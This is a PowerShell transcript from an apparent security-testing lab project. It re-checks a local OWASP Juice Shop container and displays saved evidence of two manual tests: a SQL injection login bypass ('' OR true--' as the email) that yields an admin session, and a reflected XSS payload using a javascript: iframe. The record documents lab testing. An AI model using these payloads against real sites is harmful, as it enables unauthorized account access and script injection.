@@ -1,0 +1,184 @@
+﻿**********************
+Inizio trascrizione Windows PowerShell
+Ora di inizio: 20261016102905
+Nome utente: PC-DESKTOP\leona
+Esegui come utente: PC-DESKTOP\leona
+Nome configurazione: 
+Computer PC-DESKTOP (Microsoft Windows NT 10.0.26300.0)
+Applicazione host: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe -NoLogo -NoProfile -NoExit
+ID processo: 47916
+PSVersion: 5.1.26100.9549
+PSEdition: Desktop
+PSCompatibleVersions: 1.0, 2.0, 3.0, 4.0, 5.0, 5.1.26100.9549
+BuildVersion: 10.0.26100.9549
+CLRVersion: 4.0.30319.42000
+WSManStackVersion: 3.0
+PSRemotingProtocolVersion: 2.3
+SerializationVersion: 1.1.0.1
+**********************
+Trascrizione avviata. File di output: C:\Cybersecurity-Project\06_Logs_Output\VERIFICA_DOCUMENTALE_TERMINALE_2026-10-16.txt
+PS C:\Users\leona\Documents\Codex\2026-10-14\progetto-exploitation-postexploitation-chatgpt-conversation-6abfa0b3> Get-Date -Format 'yyyy-MM-dd HH:mm:ss zzz'
+2026-10-16 10:29:18 +02:00
+PS C:\Users\leona\Documents\Codex\2026-10-14\progetto-exploitation-postexploitation-chatgpt-conversation-6abfa0b3> $imageRef = 'bkimminich/juice-shop@sha256:73c53fbf442e8337b3ea3d98c7e8550308854701ebdfce4cc39768f36b75430e'
+PS C:\Users\leona\Documents\Codex\2026-10-14\progetto-exploitation-postexploitation-chatgpt-conversation-6abfa0b3> docker version --format '{{.Client.Version}} | {{.Server.Version}}'
+29.8.2 | 29.8.2
+PS C:\Users\leona\Documents\Codex\2026-10-14\progetto-exploitation-postexploitation-chatgpt-conversation-6abfa0b3> docker image inspect $imageRef | ConvertFrom-Json | Select-Object Id,RepoDigests,Created,Os,Architecture,@{Name='Version';Expression={$_.Config.Labels.'org.opencontainers.image.version'}} | Format-List
+
+
+Id           :
+RepoDigests  :
+Created      :
+Os           :
+Architecture :
+Version      : 20.2.0
+
+
+
+PS C:\Users\leona\Documents\Codex\2026-10-14\progetto-exploitation-postexploitation-chatgpt-conversation-6abfa0b3> $img = (docker image inspect $imageRef | ConvertFrom-Json)[0]
+PS C:\Users\leona\Documents\Codex\2026-10-14\progetto-exploitation-postexploitation-chatgpt-conversation-6abfa0b3> $img | Select-Object Id,RepoDigests,Created,Os,Architecture | Format-List
+
+
+Id           : sha256:73c53fbf442e8337b3ea3d98c7e8550308854701ebdfce4cc39768f36
+               b75430e
+RepoDigests  : {bkimminich/juice-shop@sha256:73c53fbf442e8337b3ea3d98c7e8550308
+               854701ebdfce4cc39768f36b75430e}
+Created      : 2026-08-11T05:23:51.224699303Z
+Os           : linux
+Architecture : amd64
+
+
+
+PS C:\Users\leona\Documents\Codex\2026-10-14\progetto-exploitation-postexploitation-chatgpt-conversation-6abfa0b3> Set-Location 'C:\Cybersecurity-Project'
+PS C:\Cybersecurity-Project> $img.Config.Labels.'org.opencontainers.image.version'
+20.2.0
+PS C:\Cybersecurity-Project> $ctr = (docker container inspect juice-shop-vapt | ConvertFrom-Json)[0]
+PS C:\Cybersecurity-Project> $ctr | Select-Object Name,Image,@{n='Status';e={$_.State.Status}} | Format-List
+
+
+Name   : /juice-shop-vapt
+Image  : sha256:73c53fbf442e8337b3ea3d98c7e8550308854701ebdfce4cc39768f36b75430
+         e
+Status : exited
+
+
+
+PS C:\Cybersecurity-Project> $ctr.HostConfig.PortBindings.'3000/tcp' | Format-List
+
+
+HostIp   : 127.0.0.1
+HostPort : 3000
+
+
+
+PS C:\Cybersecurity-Project> Write-Host '16/10: riavvio dello stesso container locale per verifica documentale'
+16/10: riavvio dello stesso container locale per verifica documentale
+PS C:\Cybersecurity-Project> docker start juice-shop-vapt
+
+PS C:\Cybersecurity-Project> docker ps --filter name=juice-shop-vapt
+
+PS C:\Cybersecurity-Project> curl.exe -sS -i http://127.0.0.1:3000/rest/user/whoami
+{"user":{}}
+PS C:\Cybersecurity-Project> Write-Host 'MAN-001: visualizzazione traccia browser del 15/10; nessun nuovo login'
+MAN-001: visualizzazione traccia browser del 15/10; nessun nuovo login
+PS C:\Cybersecurity-Project> Get-Content '.\06_Logs_Output\MAN-001-ui-login.request.txt'
+Captured from the UI login via browser CDP; original SHA-256: c7c4a4a72d8131b3379370a4c70d25df6f12bc1036419c4e680e38bf098d9978
+POST http://127.0.0.1:3000/rest/user/login HTTP/1.1
+Accept: application/json, text/plain, */*
+Content-Type: application/json
+Referer: http://127.0.0.1:3000/
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/155.0.0.0 Safari/537.36
+
+{"email": "' OR true--", "password": "x"}
+PS C:\Cybersecurity-Project> Get-Content '.\06_Logs_Output\MAN-001-ui-login.response.redacted.txt'
+Captured from the UI login via browser CDP; token redacted
+HTTP/1.1 200 OK
+Content-Length: 784
+Content-Type: application/json; charset=utf-8
+Date: Thu, 15 Oct 2026 13:26:53 GMT
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+
+{"authentication": {"token": "[REDACTED]", "bid": 1, "umail": "admin@juice-sh.op"}}
+PS C:\Cybersecurity-Project> Write-Host 'MAN-002: visualizzazione eventi browser del 15/10; nessun nuovo XSS'
+MAN-002: visualizzazione eventi browser del 15/10; nessun nuovo XSS
+PS C:\Cybersecurity-Project> $xss = Get-Content '.\06_Logs_Output\MAN-002-browser-cdp.json' -Raw | ConvertFrom-Json
+PS C:\Cybersecurity-Project> $xss | Select-Object test_id,payload,browser_url | Format-List
+
+
+test_id     : MAN-002
+payload     : <iframe src="javascript:alert('xss')">
+browser_url : http://127.0.0.1:3000/#/search?q=%3Ciframe%20src%3D%22javascript%
+              3Aalert('xss')%22%3E
+
+
+
+PS C:\Cybersecurity-Project> $xss.events | Select-Object method,url,status,type,message | Format-Table -AutoSize
+
+method                       url                                           stat
+                                                                           us
+------                       ---                                           ----
+Network.requestWillBeSent    http://127.0.0.1:3000/
+Network.responseReceived     http://127.0.0.1:3000/                        200
+Network.requestWillBeSent    http://127.0.0.1:3000/rest/products/search?q=
+Network.responseReceived     http://127.0.0.1:3000/rest/products/search?q= 200
+Page.javascriptDialogOpening
+
+
+PS C:\Cybersecurity-Project> $xss.events[-1] | Select-Object method,type,message | Format-List
+
+
+method  : Page.javascriptDialogOpening
+type    : alert
+message : xss
+
+
+
+PS C:\Cybersecurity-Project> Stop-Transcript
+**********************
+Fine trascrizione Windows PowerShell
+Ora di fine: 20261016103101
+**********************
+**********************
+Inizio trascrizione Windows PowerShell
+Ora di inizio: 20261016103208
+Nome utente: PC-DESKTOP\leona
+Esegui come utente: PC-DESKTOP\leona
+Nome configurazione: 
+Computer PC-DESKTOP (Microsoft Windows NT 10.0.26300.0)
+Applicazione host: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe -NoLogo -NoProfile -NoExit
+ID processo: 47916
+PSVersion: 5.1.26100.9549
+PSEdition: Desktop
+PSCompatibleVersions: 1.0, 2.0, 3.0, 4.0, 5.0, 5.1.26100.9549
+BuildVersion: 10.0.26100.9549
+CLRVersion: 4.0.30319.42000
+WSManStackVersion: 3.0
+PSRemotingProtocolVersion: 2.3
+SerializationVersion: 1.1.0.1
+**********************
+Trascrizione avviata. File di output: .\06_Logs_Output\VERIFICA_DOCUMENTALE_TERMINALE_2026-10-16.txt
+PS C:\Cybersecurity-Project> Write-Host 'Ripetizione documentale: output Docker e HTTP salvati con Tee-Object'
+Ripetizione documentale: output Docker e HTTP salvati con Tee-Object
+PS C:\Cybersecurity-Project> docker ps --filter name=juice-shop-vapt --format '{{.Names}} | {{.Image}} | {{.Status}} | {{.Ports}}' | Tee-Object '.\06_Logs_Output\VERIFICA_DOCKER_PS_2026-10-16.txt'
+juice-shop-vapt | 73c53fbf442e | Up 2 minutes | 127.0.0.1:3000->3000/tcp
+PS C:\Cybersecurity-Project> curl.exe -sS -i http://127.0.0.1:3000/rest/user/whoami | Tee-Object '.\06_Logs_Output\VERIFICA_WHOAMI_2026-10-16.txt'
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 11
+ETag: W/"b-/5bSboVjVhGw3qRgvUfZjE1r1Ns"
+Vary: Accept-Encoding
+Date: Fri, 16 Oct 2026 08:32:22 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"user":{}}
+PS C:\Cybersecurity-Project> Stop-Transcript
+**********************
+Fine trascrizione Windows PowerShell
+Ora di fine: 20261016103225
+**********************
